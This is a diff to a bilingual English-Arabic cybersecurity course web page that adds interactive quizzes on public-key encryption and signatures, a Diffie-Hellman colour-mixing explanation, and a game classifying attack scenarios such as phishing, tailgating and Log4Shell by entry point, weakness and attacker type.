@@ -40,8 +40,8 @@ nav .wrap{display:flex;align-items:center;gap:14px;height:60px}
 <nav><div class="wrap">
 <span class="logo">SEC<b>OPS</b> · 3067</span>
 <div class="links">
-<details class="dd"><summary>L4 · Crypto II ▾</summary><div class="menu"><a href="#w4-keys">Key pairs</a><a href="#w4-which">▶ Which key?</a><a href="#w4-sig">Signatures &amp; PKI</a><a href="#w4-quantum">Quantum threat</a><a href="#w4-boss">🏆 Boss</a></div></details>
-<details class="dd"><summary>L5 · Threats ▾</summary><div class="menu"><a href="#w5-domains">Domains &amp; vulnerabilities</a><a href="#w5-se">Social engineering</a><a href="#w5-actors">Malware &amp; actors</a><a href="#w5-kill">Kill Chain &amp; ATT&amp;CK</a><a href="#w5-boss">🏆 Boss</a></div></details>
+<details class="dd"><summary>L4 · Crypto II ▾</summary><div class="menu"><a href="#w4-keys">Key pairs</a><a href="#w4-sim">▶ Key simulation</a><a href="#w4-which">▶ Which key?</a><a href="#w4-sig">Signatures &amp; PKI</a><a href="#w4-quantum">Quantum threat</a><a href="#w4-boss">🏆 Boss</a></div></details>
+<details class="dd"><summary>L5 · Threats ▾</summary><div class="menu"><a href="#w5-domains">Domains &amp; vulnerabilities</a><a href="#w5-sim">▶ Attack simulation</a><a href="#w5-se">Social engineering</a><a href="#w5-actors">Malware &amp; actors</a><a href="#w5-kill">Kill Chain &amp; ATT&amp;CK</a><a href="#w5-boss">🏆 Boss</a></div></details>
 <details class="dd"><summary>L6 · Risk ▾</summary><div class="menu"><a href="#w6-learn">Process &amp; strategies</a><a href="#w6-formulas">SLE · ARO · ALE formulas</a><a href="#w6-rmf">NIST RMF · VA/PT · CVSS</a><a href="#w6-blitz">▶ Concept blitz</a><a href="#w6-calc">▶ Calculator challenge</a><a href="#w6-order">▶ Order NIST RMF</a><a href="#w6-boss">🏆 Boss: CVSS 6.5</a><a href="#stage-9">🧮 Lab 4</a></div></details>
 <details class="dd"><summary>L7 · Security Ops ▾</summary><div class="menu"><a href="#stage-1">1 · Access Control</a><a href="#stage-2">2 · Firewalls &amp; Segmentation</a><a href="#fw-speed">⏱️ Firewall speed run</a><a href="#stage-3">3 · VPN &amp; PKI</a><a href="#stage-4">4 · SOC Tools</a></div></details>
 <details class="dd"><summary>L8 · Incident Response ▾</summary><div class="menu"><a href="#w12-learn">Basics &amp; roles</a><a href="#w12-event">▶ Event or incident?</a><a href="#w12-sev">▶ Severity P1–P4</a><a href="#w12-frame">Frameworks</a><a href="#w12-chain">▶ Attack chain</a><a href="#w12-evidence">Evidence &amp; containment</a><a href="#w12-vol">▶ Order of volatility</a><a href="#w12-contain">▶ Containment</a><a href="#w12-boss">🏆 Boss</a><a href="#w12-erad">▶ Eradication</a><a href="#w12-comm">Communication &amp; SITREP</a><a href="#stage-10">📝 Assignment 1</a></div></details>
@@ -98,6 +98,11 @@ h3.part i{font-style:normal;color:var(--cy);font-size:14px;border:1px solid var(
 .term{background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:14px 16px}
 .term h4{font-family:"Chakra Petch";font-size:19px;margin:0 0 6px;color:var(--cy)}
 .term .en{margin:0;font-size:15px}
+.term h4:has(.tip){display:flex;align-items:center;justify-content:space-between;gap:8px}
+.tip{min-height:0;width:32px;height:32px;padding:0;border-radius:50%;border-color:var(--cy);color:var(--cy);font-family:"Chakra Petch";font-size:16px;line-height:1;flex:none}
+.tip.on{background:var(--cy);color:var(--bg)}
+.tipx{display:none;margin-top:10px;border:1px solid var(--cy);background:rgba(53,224,207,.07);border-radius:12px;padding:10px 12px;font-size:15px}
+.tipx.on{display:block}.tipx ol{margin:6px 0;padding-inline-start:20px}.tipx li{margin:3px 0}.tipx p{margin:4px 0}
 .term .ar{margin:6px 0 0;font-size:16px}
 .term .ex{margin:10px 0 0;font-size:14px;color:var(--mute);border-top:1px dashed var(--line);padding-top:8px}
 .game{background:var(--panel);border:1px solid var(--line);border-radius:16px;padding:18px;margin-top:12px}
@@ -113,7 +118,7 @@ h3.part i{font-style:normal;color:var(--cy);font-size:14px;border:1px solid var(
 .fb.g{color:var(--grn)}.fb.r{color:var(--red)}
 .traps{background:rgba(255,194,71,.08);border:1px solid rgba(255,194,71,.35);border-radius:14px;padding:14px 18px;margin-top:22px}
 .traps h4{margin:0 0 6px;color:var(--amb);font-family:"Chakra Petch";font-size:18px}
-.traps ul{margin:0;padding-inline-start:20px}.traps li{margin:4px 0}
+.traps ul{margin:0;padding-inline-start:20px}.traps li{margin:4px 0}.traps .tren{direction:ltr;text-align:left;color:var(--mute);font-size:15px;margin-top:2px}
 .slots{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:8px;margin:12px 0}
 .slot{border:1px dashed var(--line);border-radius:10px;min-height:64px;padding:8px;font-size:14px;display:flex;align-items:center;justify-content:center;text-align:center;color:var(--mute)}
 .slot.f{border-style:solid;border-color:var(--grn);color:var(--grn);background:rgba(61,220,132,.08)}
@@ -130,25 +135,101 @@ table.log tr.r{cursor:pointer}table.log tr.r:hover td{background:var(--panel2)}
 <div class="shead"><div><small>LECTURE 4 · Week 4</small><h2>Cryptography II</h2><div class="ar">التشفير 2: المفتاح العام والخاص، التوقيع الرقمي، الشهادات، وتهديد الكوانتم</div></div><span class="badge" id="b7">Not cleared</span></div>
 <div class="story"><p>🔑 Last week: symmetric encryption is fast, but both sides need the <b>same secret key first</b>, and there is no safe way to send it over the internet. It also cannot prove <b>who</b> sent a message. Asymmetric crypto fixes both.</p><p class="ar">التشفير المتماثل سريع، بس الطرفين يحتاجون نفس المفتاح قبل، وما فيه طريقة آمنة يرسلونه فيها. وكمان ما يثبت مين المرسل. التشفير اللاتماثلي يحل المشكلتين.</p></div>
 <h3 class="part" id="w4-keys"><i>LEARN</i> Key pairs · زوج المفاتيح</h3><div class="terms" id="t7a"></div>
+<h3 class="part" id="w4-sim"><i>PLAY</i> Alice → Bob simulation · محاكاة المفاتيح</h3>
+<style>.simtabs{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:12px}.simtabs button.on{border-color:var(--cy);color:var(--cy)}.simlane{display:grid;grid-template-columns:1fr 1.5fr 1fr;gap:8px;align-items:center;margin:0 0 12px}.simp{background:var(--panel2);border:1px solid var(--line);border-radius:12px;padding:10px;text-align:center;font-size:14px;color:var(--mute)}.simp b{display:block;font-family:"Chakra Petch";font-size:17px;color:var(--ink)}.simmsg{border:1px dashed var(--cy);border-radius:12px;padding:12px;text-align:center;font-size:15px;transition:background .3s,border-color .3s}.simmsg.lk{border-style:solid;border-color:var(--amb);background:rgba(255,194,71,.08)}.simmsg.sg{border-style:solid;border-color:var(--blu);background:rgba(91,140,255,.1)}@media(max-width:560px){.simlane{grid-template-columns:1fr}}</style>
+<div class="game" id="g7sim"></div>
+<script>
+(function(){
+var el=document.getElementById('g7sim');if(!el)return;
+var KK=["Bob's public key","Bob's private key","Alice's public key","Alice's private key"],YN=["Yes · إيه","No · لا"];
+var M=[
+{name:"🔒 Secret message · رسالة سرية",goal:"Confidentiality · السرية",done:"السرية = تشفّر بمفتاح المستلم العام، وما يفكها إلا مفتاحه الخاص.",steps:[
+{q:"Alice wants to send Bob a secret. She locks the message with…",ar:"Alice تبغى ترسل سر لـ Bob. تقفل الرسالة بـ…",o:KK,a:0,w:["","Alice ما عندها مفتاح Bob الخاص، ما أحد عنده إلا Bob.","لو قفلتها بمفتاحها العام، ما يفكها إلا مفتاحها الخاص، يعني Bob ما يقدر يقراها.","مفتاح Alice العام عند الكل، فأي أحد يفكها. هذا توقيع مو سرية."],ok:"صح: السرية = مفتاح المستلم العام.",st:["lk","🔒 x9#Qv!2@… (locked for Bob)"]},
+{q:"Bob receives it. He opens it with…",ar:"Bob وصلته. يفتحها بـ…",o:KK,a:1,w:["المفتاح العام يقفل بس. اللي ينقفل بالعام ما يفتحه إلا الخاص من نفس الزوج.","","انقفلت بمفاتيح Bob، فمفاتيح Alice ما تفتحها.","انقفلت بمفاتيح Bob، فمفاتيح Alice ما تفتحها."],ok:"صح: المستلم يفك بمفتاحه الخاص.",st:["","📩 Meet at 9 (Bob can read it)"]},
+{q:"Eve stole a copy on the way. She has every PUBLIC key. Can she read it?",ar:"Eve سرقت نسخة، وعندها كل المفاتيح العامة. تقدر تقراها؟",o:YN,a:1,w:["لا، ما تنفك إلا بمفتاح Bob الخاص، والمفاتيح العامة ما تفيدها.",""],ok:"صح: بدون مفتاح Bob الخاص ما تقدر. هذي السرية.",st:["lk","🕵️ Eve sees only: x9#Qv!2@…"]}]},
+{name:"✍️ Signed message · رسالة موقّعة",goal:"Authenticity · إثبات المرسل",done:"التوقيع = مفتاحي الخاص، والتحقق = مفتاح المرسل العام. والتوقيع ما يخفي الرسالة.",steps:[
+{q:"Alice signs the message so Bob knows it is from her. She uses…",ar:"Alice توقّع عشان Bob يعرف إنها منها. تستخدم…",o:KK,a:3,w:["التوقيع لازم يكون بشي ما عنده إلا Alice. مفاتيح Bob ما تثبت إنها منها.","Alice ما عندها مفتاح Bob الخاص.","مفتاح Alice العام عند الكل، فأي أحد يقدر يزوّر التوقيع.",""],ok:"صح: التوقيع = مفتاحي الخاص (يشفّر هاش الرسالة).",st:["sg","Meet at 9 ✍️ signed by Alice"]},
+{q:"Bob checks the signature with…",ar:"Bob يتحقق من التوقيع بـ…",o:KK,a:2,w:["Alice وقّعت بزوج مفاتيحها، فالتحقق يكون بمفتاح Alice.","Alice وقّعت بزوج مفاتيحها، فالتحقق يكون بمفتاح Alice.","","Bob ما عنده مفتاح Alice الخاص، ولا أحد غيرها."],ok:"صح: التحقق = مفتاح المرسل العام. الهاشين متطابقين.",st:["sg","Meet at 9 ✅ verified: from Alice"]},
+{q:"Eve changes it to «Meet at 10» and keeps Alice's signature. Does it still verify?",ar:"Eve غيّرت الرسالة وخلّت التوقيع. يطابق؟",o:YN,a:1,w:["لا، أي تغيير في الرسالة يغيّر الهاش، فما يطابق التوقيع.",""],ok:"صح: الهاش تغيّر فالتوقيع ما يطابق (Integrity). ولاحظ إن Eve قرت الرسالة، لأن التوقيع ما يعطي سرية.",st:["sg","Meet at 10 ❌ signature does not match"]}]}];
+var mode=0,step=0,miss=0,st=["","📄 Meet at 9"],busy=false;
+function reset(m){mode=m;step=0;miss=0;busy=false;st=["","📄 Meet at 9"];draw();}
+function draw(){var m=M[mode],s=m.steps[step],h='<div class="simtabs">';
+M.forEach(function(x,i){h+='<button data-m="'+i+'"'+(i==mode?' class="on"':'')+'>'+x.name+'</button>';});
+h+='</div><div class="ghud"><span>'+m.goal+'</span><span>'+(s?'Step '+(step+1)+' / '+m.steps.length:'✅ Done')+'</span></div>';
+h+='<div class="simlane"><div class="simp"><b>👩 Alice</b>sender · المرسل</div><div class="simmsg '+st[0]+'">'+st[1]+'</div><div class="simp"><b>👨 Bob</b>receiver · المستلم</div></div>';
+if(s){h+='<div class="qbox">'+s.q+'<div class="ar">'+s.ar+'</div></div><div class="opts">';s.o.forEach(function(o,i){h+='<button data-i="'+i+'">'+o+'</button>';});h+='</div><p class="fb ar"></p>';}
+else{h+='<div class="won"><div class="disp">'+(miss?'Done':'Perfect run')+'</div><p class="ar">'+m.done+'</p><button data-r="1">Again · مرة ثانية</button></div>';}
+el.innerHTML=h;}
+el.addEventListener('click',function(e){var b=e.target.closest('button');if(!b)return;
+if(b.dataset.m){reset(+b.dataset.m);return;}if(b.dataset.r){reset(mode);return;}
+if(busy||b.dataset.i==null)return;var s=M[mode].steps[step],i=+b.dataset.i,fb=el.querySelector('.fb');
+if(i===s.a){busy=true;b.classList.add('ok');fb.className='fb ar g';fb.textContent=s.ok;st=s.st;var mm=el.querySelector('.simmsg');mm.className='simmsg '+st[0];mm.textContent=st[1];
+if(!b.dataset.x&&typeof addXP==='function')addXP(10);
+setTimeout(function(){step++;busy=false;draw();},1600);}
+else{miss++;b.classList.add('bad');b.disabled=true;el.querySelectorAll('.opts button').forEach(function(x){x.dataset.x=1;});fb.className='fb ar r';fb.textContent=s.w[i];}});
+reset(0);
+})();
+</script>
 <h3 class="part" id="w4-which"><i>PLAY</i> Which key? · أي مفتاح؟</h3><div class="game" id="g7k"></div>
 <h3 class="part" id="w4-sig"><i>LEARN</i> Digital signatures &amp; PKI · التوقيع والشهادات</h3><div class="terms" id="t7b"></div>
 <div class="game" id="g7so"></div><div class="game" id="g7co"></div><div class="game" id="g7ho"></div>
 <h3 class="part" id="w4-quantum"><i>LEARN</i> The quantum threat · تهديد الكوانتم</h3><div class="terms" id="t7c"></div>
 <h3 class="part" id="w4-boss"><i>BOSS</i> Crypto II quiz · زعيم المحاضرة</h3><div class="game" id="boss7"></div>
 <div class="traps"><h4>⚠️ Exam traps · فخاخ الاختبار</h4><ul class="ar">
-<li><b>السرية = مفتاح المستلم العام.</b> <b>التوقيع = مفتاحي الخاص.</b> والتحقق من التوقيع = مفتاح المرسل العام.</li>
-<li>التوقيع الرقمي = <b>هاش الرسالة</b> مشفّر بالمفتاح الخاص. ويعطي 3 أشياء: <b>Authenticity + Integrity + Non-repudiation</b>.</li>
-<li><b>RSA</b> = صعوبة تحليل حاصل ضرب عددين أوليين كبار. <b>Diffie-Hellman</b> = الاتفاق على سر مشترك بدون ما ينرسل.</li>
-<li><b>Hybrid:</b> اللاتماثلي للثقة وتبادل المفتاح، والمتماثل لتشفير البيانات نفسها (لأنه أسرع).</li>
-<li>سلسلة الثقة: <b>Root ← Intermediate ← Leaf</b>. لو أي حلقة منتهية أو ملغية، يطلع تحذير.</li>
-<li>الإلغاء: <b>CRL</b> أو <b>OCSP</b>. والشهادات قصيرة العمر (90 يوم لسنة) عشان تقل مدة الضرر.</li>
-<li>معايير NIST للكوانتم (أغسطس 2024): <b>ML-KEM</b> (FIPS 203) بدل تبادل المفاتيح، و<b>ML-DSA</b> (FIPS 204) و<b>SLH-DSA</b> (FIPS 205) للتواقيع.</li></ul></div>
+<li><b>السرية = مفتاح المستلم العام.</b> <b>التوقيع = مفتاحي الخاص.</b> والتحقق من التوقيع = مفتاح المرسل العام.<div class="tren"><b>Confidentiality = receiver's public key.</b> <b>Signing = my private key.</b> Checking a signature = sender's public key.</div></li>
+<li>التوقيع الرقمي = <b>هاش الرسالة</b> مشفّر بالمفتاح الخاص. ويعطي 3 أشياء: <b>Authenticity + Integrity + Non-repudiation</b>.<div class="tren">Digital signature = <b>hash of the message</b> encrypted with the private key. It gives 3 things: <b>Authenticity + Integrity + Non-repudiation</b>.</div></li>
+<li><b>RSA</b> = صعوبة تحليل حاصل ضرب عددين أوليين كبار. <b>Diffie-Hellman</b> = الاتفاق على سر مشترك بدون ما ينرسل.<div class="tren"><b>RSA</b> = it is very hard to factor the product of two large prime numbers. <b>Diffie-Hellman</b> = two people agree on a shared secret without sending it.</div></li>
+<li><b>Hybrid:</b> اللاتماثلي للثقة وتبادل المفتاح، والمتماثل لتشفير البيانات نفسها (لأنه أسرع).<div class="tren"><b>Hybrid:</b> asymmetric for trust and key exchange, symmetric to encrypt the data itself (because it is faster).</div></li>
+<li>سلسلة الثقة: <b>Root ← Intermediate ← Leaf</b>. لو أي حلقة منتهية أو ملغية، يطلع تحذير.<div class="tren">Chain of trust: <b>Root → Intermediate → Leaf</b>. If any link is expired or revoked, the browser shows a warning.</div></li>
+<li>الإلغاء: <b>CRL</b> أو <b>OCSP</b>. والشهادات قصيرة العمر (90 يوم لسنة) عشان تقل مدة الضرر.<div class="tren">Revocation: <b>CRL</b> or <b>OCSP</b>. Certificates are short-lived (90 days to 1 year) so any damage lasts less time.</div></li>
+<li>معايير NIST للكوانتم (أغسطس 2024): <b>ML-KEM</b> (FIPS 203) بدل تبادل المفاتيح، و<b>ML-DSA</b> (FIPS 204) و<b>SLH-DSA</b> (FIPS 205) للتواقيع.<div class="tren">NIST quantum standards (August 2024): <b>ML-KEM</b> (FIPS 203) replaces key exchange; <b>ML-DSA</b> (FIPS 204) and <b>SLH-DSA</b> (FIPS 205) are for signatures.</div></li></ul></div>
 </div></section>
 
 <!-- WEEK 5 -->
 <section class="stage" id="stage-8"><div class="wrap">
 <div class="shead"><div><small>LECTURE 5 · Week 5</small><h2>Threat Landscape</h2><div class="ar">مشهد التهديدات: مين يهاجم، ومن وين يدخل، وكيف</div></div><span class="badge" id="b8">Not cleared</span></div>
 <h3 class="part" id="w5-domains"><i>LEARN</i> Where attackers get in · من وين يدخلون</h3><div class="terms" id="t8a"></div>
+<h3 class="part" id="w5-sim"><i>PLAY</i> Attack simulation · محاكاة الهجوم</h3>
+<div class="game" id="g8sim"></div>
+<script>
+(function(){
+var el=document.getElementById('g8sim');if(!el)return;
+var D=["🏠 Physical","📶 Wireless","📧 Email / social","📦 Supply chain","☁️ Cloud","💾 Removable media","🎭 Deepfakes"],V=["Software flaw","Configuration","Authentication & access","Process & people"],W=["External · من برا","Insider · من داخل"];
+var HD="فكّر: من وين وصل الهجوم أول شي؟",HV="فكّر: الغلط في الكود، ولا الإعدادات، ولا الصلاحيات، ولا البشر؟",HW="فكّر: عنده صلاحية شرعية في الشركة، ولا جا من برا؟";
+function sc(name,en,ar,d,v,w,why){return {name:name,en:en,ar:ar,steps:[
+{q:"Which door did the attacker use?",ar:"من أي باب دخل؟",o:D,a:d,h:HD,ok:why[0],st:["lk","🚪 "+D[d]]},
+{q:"What weakness let it work?",ar:"وش الثغرة اللي سمحت له؟",o:V,a:v,h:HV,ok:why[1],st:["lk","🚪 "+D[d]+" · 🔓 "+V[v]]},
+{q:"Who is the attacker?",ar:"المهاجم من وين؟",o:W,a:w,h:HW,ok:why[2],st:["sg","🚪 "+D[d]+" · 🔓 "+V[v]+" · "+W[w].split(" ·")[0]]}]};}
+var S=[
+sc("📧 Salary email","Ali gets an email «Salary update 2026» and types his password on the fake page.","علي جاه إيميل «تحديث الرواتب 2026» وكتب باسورده في صفحة مزيفة.",2,3,0,["صح: الإيميل والسوشال = أكثر طريق دخول في الاختراقات الحقيقية.","صح: الموظف ما تدرّب يكشف التصيد = Process & people.","صح: الهاكر من برا الشركة = External."]),
+sc("💾 USB in the parking","A USB labeled «Salaries» is left in the parking lot. An employee plugs it into his work PC.","فلاش مكتوب عليه «رواتب» في المواقف، وموظف شبكه في جهاز الشغل.",5,3,0,["صح: الفلاش = Removable media.","صح: الموظف شبكه بدون تفكير = Process & people. وهذا اسمه Baiting.","صح: اللي رماه من برا = External."]),
+sc("☁️ Open storage","Customer files sit in cloud storage that was left open to the public.","ملفات العملاء في تخزين سحابي مفتوح للكل.",4,1,0,["صح: البيانات في السحابة = Cloud.","صح: مفتوح للكل = إعداد غلط = Configuration.","صح: أي أحد من برا يقدر يقراها = External."]),
+sc("📦 Log4Shell","A hacker sends a text that the Log4j library inside the company's app writes to the log, and his code runs.","الهاكر يرسل نص، ومكتبة Log4j داخل برنامج الشركة تسجّله، فيشتغل كوده.",3,0,0,["صح: المكتبة جاية داخل برامج من شركات ثانية = Supply chain.","صح: خلل في الكود = Software flaw. وCVSS حقها 10.0.","صح: الهاكر من برا = External."]),
+sc("🎭 Fake CEO call","Finance gets a video call from the «CEO» asking for an urgent transfer. It is a deepfake, and nobody calls back to check.","المالية جاها اتصال فيديو من «المدير» يطلب تحويل مستعجل. طلع مزيف، وما أحد اتصل يتأكد.",6,3,0,["صح: صوت أو فيديو مزيف = Deepfakes.","صح: ما فيه إجراء تحقق (اتصل بالرقم الرسمي) = Process & people.","صح: المحتال من برا = External."]),
+sc("🏠 Badge door","A stranger in a delivery uniform walks in behind staff through the badge door and reaches the server room.","شخص لابس لبس توصيل يدخل ورا الموظفين من باب البطاقة لين يوصل غرفة السيرفرات.",0,3,0,["صح: دخل بجسمه للمبنى = Physical.","صح: الموظفين خلّوه يدخل وراهم = Process & people. وهذا اسمه Tailgating.","صح: ما عنده صلاحية = External."]),
+{name:"👤 Angry admin",en:"Omar in IT is angry about his bonus. He uses his normal admin rights to delete the backups.",ar:"عمر في الـ IT زعلان على المكافأة، فاستخدم صلاحياته العادية ومسح النسخ الاحتياطية.",steps:[
+{q:"Who is the attacker?",ar:"المهاجم من وين؟",o:W,a:1,h:HW,ok:"صح: صلاحياته شرعية من الشركة = Insider.",st:["lk","👤 Insider"]},
+{q:"What kind of insider?",ar:"أي نوع؟",o:["Malicious · قاصد","Negligent · مهمل"],a:0,h:"سوّاها عن قصد ولا بالغلط؟",ok:"صح: عن قصد = Malicious. لو كان غلط بدون قصد = Negligent.",st:["lk","👤 Insider · Malicious"]},
+{q:"Why is insider impact often the highest?",ar:"ليش تأثير المهاجم الداخلي غالباً الأعلى؟",o:["His access is already legitimate","He has better hacking tools","Insiders never leave logs"],a:0,h:"وش الشي اللي عنده وما عند الهاكر اللي برا؟",ok:"صح: ما يحتاج يكسر أي باب، لأنه داخل أصلاً.",st:["sg","👤 Insider · Malicious · legit access"]}]}];
+var mode=0,step=0,miss=0,st=["","🔒 All doors closed"],busy=false;
+function reset(m){mode=m;step=0;miss=0;busy=false;st=["","🔒 All doors closed"];draw();}
+function draw(){var m=S[mode],s=m.steps[step],h='<div class="simtabs">';
+S.forEach(function(x,i){h+='<button data-m="'+i+'"'+(i==mode?' class="on"':'')+'>'+x.name+'</button>';});
+h+='</div><div class="ghud"><span>Scenario '+(mode+1)+' / '+S.length+'</span><span>'+(s?'Step '+(step+1)+' / '+m.steps.length:'✅ Done')+'</span></div>';
+h+='<div class="qbox" style="margin-bottom:12px">'+m.en+'<div class="ar">'+m.ar+'</div></div>';
+h+='<div class="simlane"><div class="simp"><b>🕵️ Attacker</b>المهاجم</div><div class="simmsg '+st[0]+'">'+st[1]+'</div><div class="simp"><b>🏢 Company</b>الشركة</div></div>';
+if(s){h+='<div class="qbox">'+s.q+'<div class="ar">'+s.ar+'</div></div><div class="opts">';s.o.forEach(function(o,i){h+='<button data-i="'+i+'">'+o+'</button>';});h+='</div><p class="fb ar"></p>';}
+else{h+='<div class="won"><div class="disp">'+(miss?'Done':'Perfect run')+'</div><p class="ar" style="text-align:center">'+(mode<S.length-1?'جرّب السيناريو الجاي.':'خلصت كل السيناريوهات.')+'</p><button data-r="1">Again · مرة ثانية</button>'+(mode<S.length-1?' <button data-n="1">Next · التالي</button>':'')+'</div>';}
+el.innerHTML=h;}
+el.addEventListener('click',function(e){var b=e.target.closest('button');if(!b)return;
+if(b.dataset.m){reset(+b.dataset.m);return;}if(b.dataset.r){reset(mode);return;}if(b.dataset.n){reset(mode+1);return;}
+if(busy||b.dataset.i==null)return;var s=S[mode].steps[step],i=+b.dataset.i,fb=el.querySelector('.fb');
+if(i===s.a){busy=true;b.classList.add('ok');fb.className='fb ar g';fb.textContent=s.ok;st=s.st;var mm=el.querySelector('.simmsg');mm.className='simmsg '+st[0];mm.textContent=st[1];
+setTimeout(function(){step++;busy=false;draw();},1800);}
+else{miss++;b.classList.add('bad');b.disabled=true;fb.className='fb ar r';fb.textContent='✗ '+s.h;}});
+reset(0);
+})();
+</script>
 <h3 class="part" id="w5-vuln"><i>PLAY</i> Sort the vulnerability · صنّف الثغرة</h3><div class="game" id="g8v"></div>
 <h3 class="part" id="w5-se"><i>LEARN</i> Social engineering &amp; phishing · الهندسة الاجتماعية</h3><div class="terms" id="t8b"></div>
 <div class="game" id="g8s"></div>
@@ -425,15 +506,16 @@ document.querySelectorAll(".dd").forEach(d=>d.addEventListener("toggle",()=>{if(
 document.addEventListener("click",e=>{if(!e.target.closest(".dd"))document.querySelectorAll(".dd").forEach(o=>o.open=false)});
 $("reset").onclick=()=>{st={xp:0,done:{}};save();paint()};
 
-function terms(id,list){$(id).innerHTML=list.map(t=>`<div class="term"><h4>${t[0]}</h4><p class="en">${t[1]}</p><p class="ar">${t[2]}</p>${t[3]?`<p class="ex">${t[3]}</p>`:""}</div>`).join("")}
+document.addEventListener("click",e=>{const b=e.target.closest(".tip");if(!b)return;const x=b.closest(".term").querySelector(".tipx");const on=x.classList.toggle("on");b.classList.toggle("on",on);b.setAttribute("aria-expanded",on)});
+function terms(id,list){$(id).innerHTML=list.map(t=>`<div class="term"><h4>${t[0]}${t[4]?`<button class="tip" aria-expanded="false" aria-label="Explain">?</button>`:""}</h4><p class="en">${t[1]}</p><p class="ar">${t[2]}</p>${t[3]?`<p class="ex">${t[3]}</p>`:""}${t[4]?`<div class="tipx ar">${t[4]}</div>`:""}</div>`).join("")}
 
 function quiz(id,rounds,onDone){const el=$(id);let i=0,h=3,score=0;
 function card(){let lock=false;const r=rounds[i];
-el.innerHTML=`<div class="ghud"><span>Question ${i+1} / ${rounds.length}</span><span>${"❤️".repeat(h)}${"🖤".repeat(3-h)}</span><span>+${score} XP</span></div><div class="gbar"><span style="width:${i/rounds.length*100}%"></span></div><div class="qbox"><div>${r.q}</div>${r.ar?`<div class="ar">${r.ar}</div>`:""}</div><div class="opts"></div><p class="fb ar"></p>`;
+el.innerHTML=`<div class="ghud"><span>Question ${i+1} / ${rounds.length}</span><span>${"❤️".repeat(h)}${"🖤".repeat(3-h)}</span><span>+${score} XP</span></div><div class="gbar"><span style="width:${i/rounds.length*100}%"></span></div><div class="qbox"><div>${r.q}</div>${r.ar?`<div class="ar"${r.hide?" hidden":""}>${r.ar}</div>`:""}</div><div class="opts"></div><p class="fb ar"></p>`;
 const o=el.querySelector(".opts"),fb=el.querySelector(".fb");
 r.o.forEach((t,j)=>{const b=document.createElement("button");b.textContent=t;b.onclick=()=>{if(lock)return;
 if(j===r.a){lock=true;b.classList.add("ok");score+=10;addXP(10);fb.className="fb ar g";fb.textContent="✓ +10 XP · "+r.w;const n=document.createElement("button");n.textContent=i<rounds.length-1?"Next · التالي":"Finish · خلصت";n.style.marginTop="10px";n.onclick=()=>{i++;i<rounds.length?card():end()};el.appendChild(n)}
-else{h--;b.classList.add("bad");b.disabled=true;fb.className="fb ar r";fb.textContent="✗ خسرت قلب. "+(r.hint||"فكر مرة ثانية.");el.querySelector(".ghud span:nth-child(2)").textContent="❤️".repeat(h)+"🖤".repeat(3-h);if(h<=0)lose()}};o.appendChild(b)})}
+else{h--;b.classList.add("bad");b.disabled=true;fb.className="fb ar r";fb.textContent="✗ خسرت قلب. "+(r.ex||r.hint||"فكر مرة ثانية.");if(r.hide){const a=el.querySelector(".qbox .ar");if(a)a.hidden=false}el.querySelector(".ghud span:nth-child(2)").textContent="❤️".repeat(h)+"🖤".repeat(3-h);if(h<=0)lose()}};o.appendChild(b)})}
 function lose(){el.innerHTML=`<div class="won"><div class="disp" style="color:var(--red)">💀 Out of hearts</div><p class="ar" style="text-align:center">خلصت القلوب. راجع التعريفات فوق وجرب مرة ثانية.</p></div>`;const b=document.createElement("button");b.textContent="Retry · من جديد";b.onclick=()=>{i=0;h=3;score=0;card()};el.querySelector(".won").appendChild(b)}
 function end(){el.innerHTML=`<div class="won"><div class="disp">✓ Cleared! +${score} XP</div><p class="ar" style="text-align:center">خلصت هالجزء والقلوب الباقية: ${h}</p></div>`;const b=document.createElement("button");b.textContent="Play again · العب مرة ثانية";b.onclick=()=>{i=0;h=3;score=0;card()};el.querySelector(".won").appendChild(b);onDone&&onDone()}
 card()}
@@ -758,7 +840,7 @@ terms("t7a",[
 ["For confidentiality","Encrypt with the RECIPIENT's public key. Only their private key can decrypt.","للسرية: تشفّر بمفتاح المستلم العام، وما يفكها إلا مفتاحه الخاص.","Alice → Bob: use Bob's public key."],
 ["For authenticity","Sign with YOUR OWN private key. Anyone checks it with your public key.","لإثبات المرسل: توقّع بمفتاحك الخاص، والكل يتحقق بمفتاحك العام.","Proves it came from you and was not changed."],
 ["RSA","Easy to multiply two big primes, almost impossible to factor the result back.","سهل تضرب عددين أوليين كبار، بس مستحيل تقريباً ترجعهم من الناتج. لذلك حجم المفتاح مهم (2048+ bit).","Security = hardness of factoring."],
-["Diffie-Hellman","Two strangers agree on a shared secret in public without ever sending it.","طرفين يتفقون على سر مشترك عبر قناة عامة بدون ما يرسلون السر نفسه. يصير مفتاح جلسة متماثل.",""],
+["Diffie-Hellman","Two strangers agree on a shared secret in public without ever sending it.","طرفين يتفقون على سر مشترك عبر قناة عامة بدون ما يرسلون السر نفسه. يصير مفتاح جلسة متماثل.","","<p><b>🎨 تخيّلها خلطة ألوان:</b></p><ol><li>Alice وBob يتفقون <b>علناً</b> على لون مشترك: <b>أصفر 🟡</b>. الكل يشوفه، حتى Eve.</li><li>كل واحد يختار لون <b>سري</b> ما يقوله لأحد: Alice <b>أحمر 🔴</b>، وBob <b>أزرق 🔵</b>.</li><li>كل واحد يخلط سرّه مع الأصفر ويرسل <b>الخلطة</b> علناً: Alice ترسل <b>برتقالي 🟠</b>، وBob يرسل <b>أخضر 🟢</b>.</li><li>كل واحد يضيف لونه السري على خلطة الثاني، فيطلع عند الاثنين <b>نفس اللون البني 🟤</b>. هذا هو <b>المفتاح المشترك</b>.</li><li>Eve شافت الأصفر والبرتقالي والأخضر، بس <b>فصل الألوان بعد ما تنخلط شبه مستحيل</b>، فما توصل للبني.</li></ol><p>🧠 <b>احفظها:</b> DH = <b>D</b>on't <b>H</b>and it over. السر نفسه <b>ما ينرسل أبداً</b>، تنرسل الخلطة بس.</p><p>وبعدها البني يصير <b>مفتاح جلسة متماثل</b> يشفّرون فيه الكلام. يعني DH للاتفاق على المفتاح، مو للتوقيع.</p>"],
 ["Hybrid crypto","Asymmetric sets up trust and the session key; symmetric encrypts the data.","اللاتماثلي (بطيء) للثقة وتبادل المفتاح، والمتماثل (سريع) يشفّر البيانات. هذا اللي يصير في HTTPS.",""]]);
 const K=["Bob's public key","Bob's private key","Alice's public key","Alice's private key"];
 quiz("g7k",[
@@ -772,7 +854,7 @@ terms("t7b",[
 ["3 properties","Authenticity · Integrity · Non-repudiation","إثبات المرسل · الرسالة ما تغيرت · المرسل ما يقدر ينكر إنه وقّع.",""],
